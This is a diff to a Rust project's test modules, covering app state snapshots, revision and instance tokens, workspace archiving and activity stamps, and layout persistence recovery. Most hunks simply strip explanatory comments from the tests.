     fn find_agent_chat_pane_id_walks_splits_and_skips_unbound() {
         let store = AppStateStore::default();
         let ws_id = store.snapshot().active_workspace_id.clone();
-        // Two chat panes in the same surface (the second splits the first).
         let pane_a = store
             .create_agent_chat_pane(&ws_id.0, None, None, None, None)
             .unwrap();
@@ -12928,10 +11203,8 @@ mod tests {
 
         assert_eq!(find_agent_chat_pane_id(root, "thread-a"), Some(pane_a));
         assert_eq!(find_agent_chat_pane_id(root, "thread-b"), Some(pane_b.clone()));
-        // Unbound / unknown thread ids never match.
         assert_eq!(find_agent_chat_pane_id(root, "thread-c"), None);
 
-        // Clearing a binding drops it from the walk.
         store.set_agent_chat_thread_id(&pane_b.0, None);
         let cleared = store.snapshot();
         let workspace = workspace_by_id(&cleared, &ws_id);
@@ -12973,18 +11246,14 @@ mod tests {
 
     #[test]
     fn get_or_create_home_workspace_is_idempotent() {
-        // Models the command body's state-level logic: if a Home workspace
-        // exists, return it; otherwise create + tag.
         let store = AppStateStore::default();
 
-        // First call: none exists → create and tag.
         let first = store.find_home_workspace_id().unwrap_or_else(|| {
             let id = store.create_empty_workspace_at_path(PathBuf::from("/tmp/home"));
             store.set_workspace_type(&id.0, WorkspaceType::Home);
             id.0
         });
 
-        // Second call: the tagged workspace is returned unchanged.
         let second = store.find_home_workspace_id().unwrap_or_else(|| {
             let id = store.create_empty_workspace_at_path(PathBuf::from("/tmp/home"));
             store.set_workspace_type(&id.0, WorkspaceType::Home);
@@ -12992,14 +11261,12 @@ mod tests {
         });
         assert_eq!(first, second, "repeat call must return the same Home id");
 
-        // Simulate a hard-delete of the Home workspace.
         {
             let mut snap = store.inner.lock().unwrap();
             snap.workspaces.retain(|w| w.workspace_id.0 != first);
         }
         assert!(store.find_home_workspace_id().is_none());
 
-        // Post-delete: next call creates a fresh Home with a new id.
         let third = store.find_home_workspace_id().unwrap_or_else(|| {
             let id = store.create_empty_workspace_at_path(PathBuf::from("/tmp/home"));
             store.set_workspace_type(&id.0, WorkspaceType::Home);
@@ -13009,16 +11276,6 @@ mod tests {
         assert_eq!(store.find_home_workspace_id(), Some(third));
     }
 
-    // ── Snapshot revision ───────────────────────────────────────────
-
-    // ── Domain deltas ───────────────────────────────────────────────
-    //
-    // The revision counter is process-wide, so every test that consumes or
-    // observes it takes [`revision_guard`] first — otherwise a parallel test
-    // stamping in between turns the exact-value assertions into coin flips.
-
-    /// Serializes the tests that consume [`SNAPSHOT_REVISION`]. Poison is
-    /// ignored: a panic in one revision test must not cascade into the rest.
     fn revision_guard() -> std::sync::MutexGuard<'static, ()> {
         static GUARD: Mutex<()> = Mutex::new(());
         GUARD.lock().unwrap_or_else(|poisoned| poisoned.into_inner())
@@ -13058,8 +11315,6 @@ mod tests {
             .expect("a first port list is a change");
         let after = store.stamped_snapshot();
 
-        // 0 is reserved for "unrevisioned" (stored state, older payloads),
-        // so the renderer can tell a stamped snapshot from a restored one.
         assert!(before.snapshot_revision > 0);
         assert!(before.snapshot_revision < git.revision);
         assert!(git.revision < ports.revision);
@@ -13088,9 +11343,6 @@ mod tests {
         assert_eq!(delta_id, workspace_id);
         assert_eq!(git.git_branch.as_deref(), Some("main"));
 
-        // The store itself carries the same values the delta shipped, so a
-        // renderer that applies the delta and a renderer that refetches a
-        // snapshot land on identical state.
         let snapshot = store.snapshot();
         let workspace = snapshot
             .workspaces
@@ -13138,13 +11390,10 @@ mod tests {
             read.snapshot_revision, stamped.snapshot_revision,
             "a fetch reports the revision it already reflects"
         );
-        // What the heartbeat publishes: the counter as last handed out.
         assert!(current_revision() >= stamped.snapshot_revision);
         assert!(store.stamped_snapshot().snapshot_revision > stamped.snapshot_revision);
     }
 
-    /// The hook endpoint re-sends the same agent session id on every event;
-    /// it emits only when the capture changed something.
     #[test]
     fn adapter_capture_writes_report_whether_they_changed_anything() {
         let store = AppStateStore::default();
@@ -13160,9 +11409,6 @@ mod tests {
         assert!(!store.set_terminal_adapter_capture("no-such-session", "k", "v"));
     }
 
-    /// `emit_terminal_status` writes the session's lifecycle fields into the app
-    /// state and then emits only when this reports a change, so a repeated
-    /// status must not schedule a snapshot.
     #[test]
     fn a_repeated_terminal_session_status_reports_no_change() {
         let store = AppStateStore::default();
@@ -13241,10 +11487,6 @@ mod tests {
         );
     }
 
-    /// The revision counter restarts at 0 every launch, so a persisted stamp
-    /// would seed the restored store above the live counter and every real
-    /// snapshot/delta/heartbeat after boot would read as older than the
-    /// baseline a client adopted.
     #[test]
     fn persisted_state_round_trips_unrevisioned() {
         let _revisions = revision_guard();
@@ -13256,20 +11498,8 @@ mod tests {
         let restored: AppStateSnapshot = serde_json::from_str(&json).unwrap();
 
         assert_eq!(restored.snapshot_revision, 0);
-        // The token names the process that stamped that revision, so it has to
-        // go with it. A restored snapshot carrying a live-looking token would
-        // claim a baseline belonging to a process that no longer exists.
         assert_eq!(restored.snapshot_instance, "");
     }
-
-    // ── Instance token (the live-restart web-remote freeze) ─────────
-    //
-    // `SNAPSHOT_REVISION` is process-lifetime and restarts at 0. A web-remote
-    // browser outlives a backend restart holding a `lastSeenRevision` from the
-    // dead process, so every message from the new one looked stale and the
-    // page froze. The token is what makes a restart distinguishable from a
-    // late/duplicate emit — it is the ONLY thing that does, since the numbers
-    // alone are indistinguishable.
 
     #[test]
     fn every_stamped_emit_carries_the_instance_token() {
@@ -13280,14 +11510,9 @@ mod tests {
         let snapshot = store.stamped_snapshot();
         assert!(!snapshot.snapshot_instance.is_empty());
 
-        // A read-only baseline is stamped too: a resync fetch is exactly the
-        // message a just-restarted client uses to rebase.
         let read = store.snapshot_at_current_revision();
         assert_eq!(read.snapshot_instance, snapshot.snapshot_instance);
 
-        // Deltas share the counter, so they must share the token that scopes
-        // it — otherwise a delta from a new process could be applied onto the
-        // previous process's baseline.
         let delta = store
             .update_workspace_git_info_delta(&workspace_id, git_of("feature", 2))
             .expect("a first git write is a change");
@@ -13316,7 +11541,6 @@ mod tests {
             heartbeat
         );
 
-        // An older backend's payloads carry neither field.
         let legacy: RevisionHeartbeat =
             serde_json::from_str(r#"{"revision":3}"#).unwrap();
         assert_eq!(legacy.instance, "");
@@ -13327,10 +11551,6 @@ mod tests {
         assert_eq!(legacy_delta.instance, "");
     }
 
-    /// What boot actually does: seed the store from `layout.json`, then serve
-    /// the first read to the renderer / web client. That baseline has to sit in
-    /// the same sequence as the deltas that follow it, not at the persisted
-    /// number.
     #[test]
     fn boot_seeded_snapshot_reads_the_live_revision() {
         let _revisions = revision_guard();
@@ -13352,14 +11572,11 @@ mod tests {
 
     #[test]
     fn snapshot_revision_deserializes_from_a_payload_without_the_field() {
-        // Old layout.json files predate the field; they must still load.
         let mut json = serde_json::to_value(AppStateStore::default().snapshot()).unwrap();
         json.as_object_mut().unwrap().remove("snapshot_revision");
         let restored: AppStateSnapshot = serde_json::from_value(json).unwrap();
         assert_eq!(restored.snapshot_revision, 0);
     }
-
-    // ── Narrow accessors ────────────────────────────────────────────
 
     #[test]
     fn workspace_cwd_reads_one_path_without_a_full_snapshot() {
@@ -13409,10 +11626,6 @@ mod archived_workspace_tests {
 
     #[test]
     fn add_archived_workspace_dedupes_on_location() {
-        // Re-archiving the same on-disk location must replace the stale
-        // entry, not accumulate ghosts — the dedupe key is the
-        // (cwd, worktree_path) pair, NOT the workspace id (which changes
-        // on every archive/restore cycle).
         let store = AppStateStore::default();
         let first = sample_entry("/tmp/repo/wt", Some("/tmp/repo/wt"));
         let second = sample_entry("/tmp/repo/wt", Some("/tmp/repo/wt"));
@@ -13431,9 +11644,6 @@ mod archived_workspace_tests {
 
     #[test]
     fn add_archived_workspace_keeps_distinct_locations() {
-        // A root-checkout entry (worktree_path=None) and a worktree
-        // entry that happens to share the cwd string are DIFFERENT
-        // locations — the pair key must keep both.
         let store = AppStateStore::default();
         store.add_archived_workspace(sample_entry("/tmp/repo", None));
         store.add_archived_workspace(sample_entry("/tmp/repo", Some("/tmp/repo/wt")));
@@ -13495,11 +11705,6 @@ mod archived_workspace_tests {
 
     #[test]
     fn restore_workspace_pinned_at_replays_the_archived_timestamp() {
-        // The unarchive path's contract: a workspace that was pinned when it
-        // was archived comes back pinned *at the moment the user pinned it*,
-        // not at the moment they restored it. `set_workspace_pinned` cannot
-        // express this — it always stamps now — so the round trip goes
-        // through the verbatim setter.
         let store = AppStateStore::default();
         let ws_id = store.create_workspace_at_path(PathBuf::from("/tmp/archive-restore-pin"));
         store
@@ -13527,7 +11732,6 @@ mod archived_workspace_tests {
         };
         let original_pinned_at = entry.pinned_at.expect("archived entry keeps the pin");
 
-        // Simulate the restore landing on a fresh, unpinned workspace.
         store
             .set_workspace_pinned(&ws_id.0, false)
             .expect("workspace exists");
@@ -13544,8 +11748,6 @@ mod archived_workspace_tests {
             "restore must replay the archived timestamp, not stamp a new one"
         );
 
-        // Idempotent: re-running the restore emits nothing and rewrites
-        // nothing, matching `set_workspace_pinned`'s contract.
         assert_eq!(
             store.restore_workspace_pinned_at(&ws_id.0, entry.pinned_at),
             Ok(false)
@@ -13559,9 +11761,6 @@ mod archived_workspace_tests {
 
     #[test]
     fn snapshot_without_archived_workspaces_field_still_deserializes() {
-        // Backward compat: layout.json files written before the archive
-        // feature have no `archived_workspaces` key. Simulate one by
-        // serializing a current snapshot and deleting the key.
         let snapshot = default_app_state();
         let mut value = serde_json::to_value(&snapshot).expect("serialize snapshot");
         let map = value.as_object_mut().expect("snapshot serializes to object");
@@ -13580,9 +11779,6 @@ mod archived_workspace_tests {
 
     #[test]
     fn archived_entries_round_trip_through_snapshot_serde() {
-        // The persistence path serializes the WHOLE snapshot; entries
-        // must survive the round trip in the fields that matter for
-        // restore, including the pin.
         let store = AppStateStore::default();
         let mut archived = sample_entry("/tmp/repo/wt", Some("/tmp/repo/wt"));
         archived.pinned_at = Some(1_700_000_000_123);
@@ -13595,17 +11791,10 @@ mod archived_workspace_tests {
 
 }
 
-/// Coverage for the backend-owned workspace activity stamps
-/// (`last_active_at` / `last_visited_at`) that the sidebar's idle sweep
-/// reads: who stamps them, that they persist, and that the boot backfill
-/// dates old workspaces without ever inventing a timestamp.
 #[cfg(test)]
 mod workspace_activity_tests {
     use super::*;
 
-    /// Initialize a repo whose single commit is dated `unix_seconds`, so a
-    /// test can tell a commit-derived stamp apart from the directory mtime
-    /// (which is unavoidably "now").
     fn init_repo_committed_at(dir: &Path, unix_seconds: i64) {
         let date = format!("{unix_seconds} +0000");
         let run = |args: &[&str]| {
@@ -13637,8 +11826,6 @@ mod workspace_activity_tests {
         ]);
     }
 
-    /// The active workspace of a freshly built default store, cloned out
-    /// so assertions don't hold the state lock.
     fn active_workspace_of(store: &AppStateStore) -> WorkspaceSnapshot {
         let snapshot = store.snapshot();
         snapshot
@@ -13649,9 +11836,6 @@ mod workspace_activity_tests {
             .expect("the default store always has an active workspace")
     }
 
-    /// A store holding two workspaces with the first one active, so a
-    /// switch has both an incoming and an outgoing side. Every creation
-    /// path activates what it creates, hence the explicit switch back.
     fn store_with_two_workspaces() -> (AppStateStore, WorkspaceId, WorkspaceId) {
         let store = AppStateStore::default();
         let first = store.snapshot().active_workspace_id.clone();
@@ -13660,8 +11844,6 @@ mod workspace_activity_tests {
         (store, first, second)
     }
 
-    /// Wipe every visit stamp so an assertion can only pass on a stamp the
-    /// call under test wrote.
     fn clear_visit_stamps(store: &AppStateStore) {
         let mut snapshot = store.snapshot();
         for workspace in snapshot.workspaces.iter_mut() {
@@ -13670,9 +11852,6 @@ mod workspace_activity_tests {
         store.replace_snapshot(snapshot);
     }
 
-    /// Point the default store's single workspace at `cwd` with no
-    /// activity stamp — the shape a workspace persisted before the field
-    /// existed loads in.
     fn store_with_unstamped_workspace(cwd: &str) -> AppStateStore {
         let store = AppStateStore::default();
         let mut snapshot = store.snapshot();
@@ -13691,13 +11870,10 @@ mod workspace_activity_tests {
             .active_pane_id
             .clone();
 
-        // Start from "never active" so the assertion cannot pass on the
-        // create-time stamp.
         let mut snapshot = store.snapshot();
         snapshot.workspaces[0].last_active_at = None;
         store.replace_snapshot(snapshot);
 
-        // Idle is the absence of work — it must not stamp.
         store.set_pane_status(&pane_id.0, PaneStatus::Idle);
         assert_eq!(active_workspace_of(&store).last_active_at, None);
 
@@ -13708,7 +11884,6 @@ mod workspace_activity_tests {
             .expect("working must stamp the owning workspace");
         assert!(stamped >= before);
 
-        // Permission and Review are equally "the agent did something".
         for status in [PaneStatus::Permission, PaneStatus::Review] {
             let mut snapshot = store.snapshot();
             snapshot.workspaces[0].last_active_at = None;
@@ -13767,9 +11942,6 @@ mod workspace_activity_tests {
 
     #[test]
     fn switching_away_stamps_the_outgoing_workspace_as_visited() {
-        // The workspace you just watched must not turn unread the instant
-        // you leave it: the pane writers stamp `last_active_at` while it is
-        // focused, so the visit has to be extended to the moment of leaving.
         let (store, first, second) = store_with_two_workspaces();
         clear_visit_stamps(&store);
 
@@ -13799,8 +11971,6 @@ mod workspace_activity_tests {
         let (store, first, second) = store_with_two_workspaces();
         clear_visit_stamps(&store);
 
-        // Activating the already-active workspace has no outgoing side —
-        // it must not stamp the workspace the user is *not* in.
         assert!(store.activate_workspace(&first.0));
         let snapshot = store.snapshot();
         assert!(
@@ -13827,8 +11997,6 @@ mod workspace_activity_tests {
 
     #[test]
     fn activating_with_no_previous_workspace_stamps_only_the_target() {
-        // First activation of a session (or after the active id was cleared)
-        // names no outgoing workspace — the lookup must simply find nothing.
         let store = AppStateStore::default();
         let workspace_id = store.snapshot().active_workspace_id.clone();
         let mut snapshot = store.snapshot();
@@ -13840,9 +12008,6 @@ mod workspace_activity_tests {
         assert!(active_workspace_of(&store).last_visited_at.is_some());
     }
 
-    /// Two workspaces that each own one terminal pane, first active — the
-    /// pane- and session-addressed activation paths need a real pane in a
-    /// *non-active* workspace to aim at.
     fn store_with_two_terminal_workspaces() -> (AppStateStore, WorkspaceId, WorkspaceId) {
         let store = AppStateStore::default();
         let mut snapshot = store.snapshot();
@@ -13872,10 +12037,6 @@ mod workspace_activity_tests {
 
     #[test]
     fn activating_a_session_or_pane_across_workspaces_stamps_the_switch() {
-        // Jump-to-session navigation activates by session id, not workspace
-        // id, and pane focus by pane id — both must still close the outgoing
-        // visit and stamp the incoming one, or the sidebar's unread state
-        // lies after every such jump.
         let activations: [fn(&AppStateStore) -> bool; 2] = [
             |store| store.activate_terminal_session("session-second"),
             |store| store.activate_pane("pane-second"),
@@ -13907,9 +12068,6 @@ mod workspace_activity_tests {
 
     #[test]
     fn activating_a_pane_inside_the_active_workspace_stamps_nothing() {
-        // Focus moves within the workspace the user is already looking at
-        // are not visits — stamping them would also clear Review badges
-        // for panes the user never glanced at.
         let (store, first, _second) = store_with_two_terminal_workspaces();
         let pane_id = {
             let snapshot = store.snapshot();
@@ -13937,13 +12095,6 @@ mod workspace_activity_tests {
         );
     }
 
-    // ── activation delta ──────────────────────────────────────────────
-    //
-    // The activate command ships an `ActiveWorkspace` delta instead of a
-    // full snapshot. The delta has to describe every write the switch made
-    // so the renderer's copy ends up identical to what the snapshot would
-    // have carried; these tests pin that equivalence.
-
     fn unwrap_activation(delta: &RevisionedDelta) -> (&str, Option<&str>, i64, Option<i64>, &[String]) {
         match &delta.delta {
             AppStateDelta::ActiveWorkspace {
@@ -13967,7 +12118,6 @@ mod workspace_activity_tests {
     fn activation_delta_mirrors_the_switch_writes() {
         let (store, first, second) = store_with_two_terminal_workspaces();
         clear_visit_stamps(&store);
-        // Seed the state the switch is expected to clear.
         let (review_pane, other_pane) = {
             let mut snapshot = store.snapshot();
             let target = snapshot
@@ -13991,7 +12141,6 @@ mod workspace_activity_tests {
             snapshot
                 .pane_statuses
                 .insert(review_pane.clone(), PaneStatus::Review);
-            // A Review pane outside the target's active surface must survive.
             snapshot
                 .pane_statuses
                 .insert(other_pane.clone(), PaneStatus::Review);
@@ -14013,8 +12162,6 @@ mod workspace_activity_tests {
         assert_eq!(previous, Some(first.0.as_str()));
         assert_eq!(cleared, [review_pane.clone()]);
 
-        // The delta's stamps are the stamps the store actually wrote — the
-        // renderer applies them verbatim, so they must not be re-sampled.
         let snapshot = store.snapshot();
         assert_eq!(snapshot.active_workspace_id, second);
         let incoming = snapshot
@@ -14058,7 +12205,6 @@ mod workspace_activity_tests {
         let (workspace_id, previous, _visited, previous_visited, cleared) =
             unwrap_activation(&delta);
         assert_eq!(workspace_id, first.0);
-        // Same id on both sides tells the renderer this is a re-activation.
         assert_eq!(previous, Some(first.0.as_str()));
         assert_eq!(previous_visited, None, "nothing was left, so nothing is stamped as left");
         assert!(cleared.is_empty());
@@ -14066,8 +12212,6 @@ mod workspace_activity_tests {
 
     #[test]
     fn activation_delta_wire_shape_matches_the_frontend_contract() {
-        // Pinned to `ActiveWorkspaceDelta` in `src/tauri/types.ts`: the frontend
-        // switch on `domain` and the field names are what it reads.
         let delta = RevisionedDelta {
             revision: 7,
             instance: "inst".into(),
@@ -14101,10 +12245,6 @@ mod workspace_activity_tests {
 
     #[test]
     fn adoption_shells_leave_activity_unknown_for_the_backfill() {
-        // A workspace adopted from another device has a real history that
-        // simply happened elsewhere. Stamping `now` would present a
-        // month-old checkout as brand new AND lock the backfill out of it,
-        // since the backfill only fills `None`.
         let store = AppStateStore::default();
         let worktree = store.create_synced_workspace_shell(
             "codemux/feature-x".into(),
@@ -14136,10 +12276,6 @@ mod workspace_activity_tests {
 
     #[test]
     fn activity_backfill_dates_an_adopted_workspace_once_its_pull_clears_host_id() {
-        // The backfill skips host-backed workspaces, and an adoption shell
-        // carries `host_id` until its files land. Adoption clears it as soon
-        // as the pull succeeds, so the next boot pass reads the real date out
-        // of the git history that came across with the checkout.
         let dir = tempfile::tempdir().expect("tempdir");
         let commit_seconds = 1_609_459_200_i64;
         init_repo_committed_at(dir.path(), commit_seconds);
@@ -14164,8 +12300,6 @@ mod workspace_activity_tests {
                 .last_active_at
         };
 
-        // Still host-backed: the path names a directory on the other device
-        // as far as this pass knows, so it is left alone.
         store.backfill_workspace_activity();
         assert_eq!(dated(&store), None, "a pending pull must not be dated");
 
@@ -14198,8 +12332,6 @@ mod workspace_activity_tests {
         let missing = std::env::temp_dir().join("codemux-activity-backfill-does-not-exist");
         let store = store_with_unstamped_workspace(&missing.display().to_string());
 
-        // Must not panic, and must not invent "now" — an unknown date has
-        // to stay unknown so the idle sweep declines to act on it.
         store.backfill_workspace_activity();
         assert_eq!(store.snapshot().workspaces[0].last_active_at, None);
         assert_eq!(derive_last_activity_ms(&missing), None);
@@ -14225,8 +12357,6 @@ mod workspace_activity_tests {
 
     #[test]
     fn old_snapshot_without_activity_stamps_deserializes_and_persists_new_ones() {
-        // Old layout.json files have neither key. Simulate one by
-        // serializing a current snapshot and deleting them.
         let snapshot = default_app_state();
         let mut value = serde_json::to_value(&snapshot).expect("serialize snapshot");
         let workspace = value["workspaces"][0]
@@ -14243,8 +12373,6 @@ mod workspace_activity_tests {
         assert_eq!(restored.workspaces[0].last_active_at, None);
         assert_eq!(restored.workspaces[0].last_visited_at, None);
 
-        // And a stamped workspace survives the persistence round trip —
-        // these are durable history, not runtime state like pane_statuses.
         let mut stamped = restored;
         stamped.workspaces[0].last_active_at = Some(1_700_000_000_000);
         stamped.workspaces[0].last_visited_at = Some(1_700_000_001_000);
@@ -14256,12 +12384,6 @@ mod workspace_activity_tests {
 
 }
 
-/// Metadata change detection — the emit gate for the background sweeps.
-///
-/// The 5 s git sweep emits a full snapshot only when one of these writes
-/// reports a change. A false positive here reinstates the unconditional
-/// per-tick emit they exist to prevent; a false negative strands a stale
-/// sidebar row until some other write emits.
 #[cfg(test)]
 mod metadata_change_tests {
     use super::*;
@@ -14314,8 +12436,6 @@ mod metadata_change_tests {
         let worker_a = a.clone();
         let worker_b = b.clone();
         let batch = std::thread::spawn(move || {
-            // Repo A has its answer, but the actual batch cannot publish it
-            // until the later repo B lookup returns. No sleeps or real I/O.
             let answer_a = pr_lookup_result(10);
             a_done_tx.send(()).unwrap();
             b_release_rx.recv().unwrap();
@@ -14648,11 +12768,6 @@ mod metadata_change_tests {
 
     #[test]
     fn pr_head_branch_is_stored_and_gates_the_change_flag() {
-        // The head branch is what lets the sidebar tell a current-branch
-        // association from the badge-only side-branch fallback, and only the
-        // former may auto-settle a workspace. A badge whose number and state
-        // hold still while its head branch moves has therefore changed
-        // meaning, and must still be emitted.
         let store = AppStateStore::default();
         let id = store.create_workspace().0;
 
@@ -14737,8 +12852,6 @@ mod metadata_change_tests {
 
 #[cfg(test)]
 mod reserved_workspace_id_tests {
-    //! A receipt names a workspace before it exists, so creation must accept
-    //! that reserved id and stay idempotent on it.
     use super::*;
 
     #[test]
@@ -14783,9 +12896,6 @@ mod reserved_workspace_id_tests {
         assert_eq!(store.snapshot().active_workspace_id, unreserved, "select takes focus");
     }
 
-    /// Concurrent opens of one folder under their own reservations: one
-    /// creates the workspace and every other gets it back, because each
-    /// looks for it and inserts under one acquisition of the lock.
     #[test]
     fn concurrent_opens_of_one_folder_make_one_workspace() {
         use std::sync::{Arc, Barrier};
@@ -14918,7 +13028,6 @@ mod persisted_layout_tests {
     fn an_unreadable_layout_is_kept_aside_not_lost() {
         let dir = tempfile::tempdir().unwrap();
         let path = dir.path().join("layout.json");
-        // A layout this build cannot parse, e.g. one a newer build wrote.
         let original = r#"{"workspaces":[{"tabs":[{"kind":"from-the-future"}]}]}"#;
         fs::write(&path, original).unwrap();
 
@@ -14986,8 +13095,6 @@ mod persisted_layout_tests {
 
         for boot in 0..2 {
             if boot == 1 {
-                // Crash boundary: the primary was set aside but the session
-                // still has the base from before quarantine.
                 fs::write(&session, &before_quarantine).unwrap();
             }
             let loaded = load_persisted_state_checked().unwrap().expect("valid recovery session");
@@ -15128,7 +13235,6 @@ mod persisted_layout_tests {
         crate::workspaces_sync::reconcile_from_state(&db, &store).unwrap();
         assert!(db.list_dirty_workspaces_sync().iter().any(|r|
             r.workspace_id.as_deref() == Some(&explicitly_closed.0) && r.deleted_at.is_some()));
-        // Discard the copy and boot the repaired primary again: normal cleanup resumes.
         fs::remove_file(retained).unwrap();
         save_layout_to(&path, &default_app_state()).unwrap();
         store.replace_snapshot(load_persisted_state_checked().unwrap().unwrap());
@@ -15176,12 +13282,10 @@ mod persisted_layout_tests {
         fs::write(&path, "not json").unwrap();
         assert!(matches!(load_layout_from(&path), PersistedLayout::Unreadable { preserved: true }));
 
-        // A previous release saved its fallback directly at the primary path.
         save_layout_to(&path, &default_app_state()).unwrap();
         assert!(matches!(load_layout_from(&path), PersistedLayout::Loaded(_)));
         assert!(recovery_pending_at(&path), "a parsable fallback must not end the recovery");
 
-        // Discarding (or restoring) the set-aside copy ends it.
         for entry in fs::read_dir(dir.path()).unwrap() {
             let entry = entry.unwrap();
             if entry.file_name().to_string_lossy().starts_with("layout.json.unreadable-") {
@@ -15215,7 +13319,6 @@ mod persisted_layout_tests {
 
         let backup = fs::read_to_string(recovery_marker(&layout)).unwrap();
         fs::remove_file(dir.path().join(backup.trim())).unwrap();
-        // An active workspace survives orphan cleanup, so only the disk cap can evict it.
         crate::scrollback::cleanup_on_startup(&base, true, recovery_pending_at(&layout), &["ws".into()], 1);
         assert!(!workspace.exists());
     }
@@ -15235,8 +13338,6 @@ mod persisted_layout_tests {
         };
         fs::write(&path, "first broken layout").unwrap();
         assert!(matches!(load_layout_from(&path), PersistedLayout::Unreadable { preserved: true }));
-        // The fallback layout later turns unreadable too — in the same
-        // millisecond, even: the names still differ.
         fs::write(&path, "second broken layout").unwrap();
         assert!(matches!(load_layout_from(&path), PersistedLayout::Unreadable { preserved: true }));
         let both = asides(dir.path());
@@ -15252,18 +13353,15 @@ mod persisted_layout_tests {
     fn a_torn_marker_entry_keeps_recovery_pending_across_restarts() {
         let dir = tempfile::tempdir().unwrap();
         let path = dir.path().join("layout.json");
-        // An earlier copy, whose marker entry was torn mid-write.
         fs::write(dir.path().join("layout.json.unreadable-1700000000000-0123abcd"), "earliest").unwrap();
         fs::write(recovery_marker(&path), "layout.json.unreadable-17000").unwrap();
 
-        // Another unreadable layout is set aside, then the fallback saved.
         fs::write(&path, "not json").unwrap();
         assert!(matches!(load_layout_from(&path), PersistedLayout::Unreadable { preserved: true }));
         let marker = fs::read_to_string(recovery_marker(&path)).unwrap();
         assert!(marker.starts_with("layout.json.unreadable-17000\n"), "the torn line stays on its own: {marker:?}");
         save_layout_to(&path, &default_app_state()).unwrap();
 
-        // Even with the newer copy discarded, the torn entry cannot vouch.
         for entry in fs::read_dir(dir.path()).unwrap() {
             let entry = entry.unwrap();
             let name = entry.file_name().to_string_lossy().into_owned();
@@ -15288,7 +13386,6 @@ mod persisted_layout_tests {
         }
     }
 
-    // Unix only: the directory sync is a Unix step.
     #[cfg(unix)]
     #[test]
     fn the_layout_keeps_its_name_until_its_copy_is_durable() {
@@ -15334,7 +13431,6 @@ mod persisted_layout_tests {
         assert_eq!(kept.len(), 1);
         assert_eq!(fs::read_link(&kept[0]).unwrap(), target, "the link itself is what was kept");
 
-        // A later save writes a fresh layout.json; the kept link is untouched.
         save_layout_to(&path, &default_app_state()).unwrap();
         assert_eq!(fs::read_link(&kept[0]).unwrap(), target);
         assert!(recovery_pending_at(&path));
@@ -15344,7 +13440,6 @@ mod persisted_layout_tests {
     fn recovery_state_that_cannot_be_read_still_counts_as_pending() {
         let dir = tempfile::tempdir().unwrap();
         let path = dir.path().join("layout.json");
-        // A marker that cannot be read as a file.
         fs::create_dir(recovery_marker(&path)).unwrap();
         assert!(recovery_pending_at(&path));
         fs::remove_dir(recovery_marker(&path)).unwrap();
@@ -15361,8 +13456,6 @@ mod persisted_layout_tests {
         }
     }
 
-    // Unix only: a read-only directory is how this test makes setting the
-    // layout aside fail.
     #[cfg(unix)]
     #[test]
     fn a_layout_that_cannot_be_set_aside_is_never_saved_over() {
@@ -15375,7 +13468,6 @@ mod persisted_layout_tests {
         fs::set_permissions(dir.path(), fs::Permissions::from_mode(0o755)).unwrap();
         assert!(matches!(layout, PersistedLayout::Unreadable { preserved: false }));
 
-        // Writes work again, but saving stays paused for this run.
         TEST_SAVES_BLOCKED.with(|b| b.set(Some(true)));
         let saved = save_layout_to(&path, &default_app_state());
         TEST_SAVES_BLOCKED.with(|b| b.set(None));
